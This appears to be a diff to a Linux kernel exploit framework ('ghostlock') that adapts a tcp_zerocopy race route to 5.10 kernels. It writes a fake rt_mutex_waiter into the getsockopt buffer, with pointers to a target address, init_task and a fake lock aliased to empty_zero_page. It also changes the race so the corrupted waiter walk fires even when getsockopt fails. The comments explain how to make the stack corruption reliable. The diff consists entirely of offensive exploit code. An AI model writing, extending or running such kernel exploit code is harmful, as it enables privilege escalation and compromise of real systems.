@@ -318,6 +318,65 @@ namespace ghostlock::route::tcp_zerocopy {
             support::put64(zc.data(), 0x28, waiter_task);
             support::put64(zc.data(), 0x30, (session::g_exploit_session.heap.current.fake_lock));
 
+            /* GL_TCP_DELTA: the 5.10 rt_waiter sits at a different distance from
+             * the tcp_zerocopy_receive `zc` stack frame than the 6.1 layout this
+             * route shipped with. When set, the zc bytes are re-laid as a flat
+             * 5.10 rt_mutex_waiter shifted by DELTA words of the waiter: the
+             * fields {tree.pc=pc, right=0, left=TARGET, pi.pc=pc, pi.right=0,
+             * pi.left=TARGET, task=init_task, lock=fake_lock, prio=140} are
+             * written at waiter-relative offsets 0x00..0x48 minus DELTA, so the
+             * window's fixed position meets the fields wherever they are. */
+            if (const char *delta_env = getenv("GL_TCP_DELTA")) {
+                const int32_t delta = static_cast<int32_t>(strtoul(delta_env, nullptr, 0));
+                const uint64_t pc = (session::g_exploit_session.heap.current.fake_right);
+                const uintptr_t target = request->target;
+                /* waiter-relative field table (flat 5.10 rt_mutex_waiter) */
+                const struct { int32_t off; uint64_t val; const char *name; } fields[] = {
+                    {0x00, pc, "tree_pc"},
+                    {0x08, 0, "tree_right"},
+                    {0x10, target, "tree_left"},
+                    {0x18, pc, "pi_pc"},
+                    {0x20, 0, "pi_right"},
+                    {0x28, target, "pi_left"},
+                    {0x38, waiter_task, "task"},
+                    {0x30, (session::g_exploit_session.heap.current.fake_lock), "lock"},
+                    {0x40, kernel::FAKE_WAITER_PRIO, "prio"},
+                    {0x48, 0, "deadline"},
+                };
+                std::fill(zc.begin(), zc.end(), 0);
+                for (const auto &f : fields) {
+                    const int32_t zc_off = f.off - delta * 8;
+                    if (zc_off >= 0 && zc_off + 8 <= 0x40 &&
+                        !(f.off == 0x10 && target == 0) &&
+                        !(f.off == 0x28 && target == 0)) {
+                        support::put64(zc.data(), zc_off, f.val);
+                    }
+                }
+                /* GL_TCP_LOCKOFF: override the fake-lock pointer (the waiter's
+                 * lock field @ +0x30). The leaked sprayed page's content at
+                 * +0xe80 is unverifiable on this kernel; empty_zero_page's
+                 * linear alias is guaranteed all-zero, so pointing the fake
+                 * lock there makes the walk deterministic: trylock ok, trivial
+                 * enqueue, owner-NULL exit, init_task wake. */
+                if (const char *lockoff = getenv("GL_TCP_LOCKOFF")) {
+                    (void) lockoff;
+                    const char *vb = getenv("GL_KERNEL_VBASE");
+                    const uintptr_t zpage = vb
+                            ? static_cast<uintptr_t>(strtoull(vb, nullptr, 16)) +
+                              (ghostlock::profile::empty_zero_page() -
+                               ghostlock::kernel::KIMAGE_TEXT_BASE)
+                            : ghostlock::profile::empty_zero_page();
+                    const int32_t zc_off = 0x30 - delta * 8;
+                    if (zc_off >= 0 && zc_off + 8 <= 0x40) {
+                        support::put64(zc.data(), zc_off, zpage);
+                    }
+                    pr_info("tcp zc lock=zpage %#zx delta=%d\n",
+                            (size_t) zpage, delta);
+                }
+                pr_info("tcp zc delta=%d win=[%#x,%#x)\n", delta,
+                        delta * 8, delta * 8 + 0x40);
+            }
+
             socklen_t len = static_cast<socklen_t>(zc.size());
             errno = 0;
             int32_t ret = getsockopt(client_fd.get(), IPPROTO_TCP,
@@ -325,8 +384,13 @@ namespace ghostlock::route::tcp_zerocopy {
                                  &len);
             int32_t saved_errno = errno;
             /* release the consumer only once the zerocopy write landed in the
-         * waiter frame; earlier release walks a half-written waiter */
-            if (i >= arm_seq && ret == 0) {
+         * waiter frame; earlier release walks a half-written waiter.
+         * arm even when getsockopt fails: do_tcp_getsockopt copy_from_user's
+         * the whole window onto the kernel stack before the receive checks
+         * that return -EINVAL (5.10 has no queued zerocopy data here), so the
+         * deposit is already done and the walk must fire. */
+            if (i >= arm_seq) {
+                const char *arm_once = getenv("GL_TCP_ARM_ONCE");
                 race->consumer_go.store(i);
                 for (int32_t spin = 0; spin < post_hold; spin++) {
                     __asm__ volatile (
@@ -336,6 +400,12 @@ namespace ghostlock::route::tcp_zerocopy {
                     ::: "memory");
                 }
                 route::tcp_wait_for_consumer_idle(this);
+                if (arm_once) {
+                    /* one armed walk only: isolate single-walk behavior from
+                     * multi-walk interactions in the hang diagnostics */
+                    pr_info("tcp route arm-once seq=%d ret=%d\n", i, ret);
+                    break;
+                }
             }
 
             int32_t calls = race->consumer_calls.load();
